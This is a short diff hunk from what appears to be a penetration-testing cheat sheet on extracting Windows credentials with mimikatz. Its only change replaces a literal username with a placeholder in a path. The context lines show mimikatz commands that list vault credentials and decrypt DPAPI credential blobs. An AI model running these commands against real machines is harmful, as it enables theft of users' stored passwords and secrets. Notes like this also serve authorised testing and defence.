@@ -146,7 +146,7 @@ mimikatz # vault::cred
 mimikatz # vault::list
 
 # Decrypt DPAPI blobs
-mimikatz # dpapi::cred /in:C:\Users\user\AppData\Local\Microsoft\Credentials\{GUID}
+mimikatz # dpapi::cred /in:C:\Users\<USER>\AppData\Local\Microsoft\Credentials\{GUID}
 ```
 
 ### Master Key Extraction
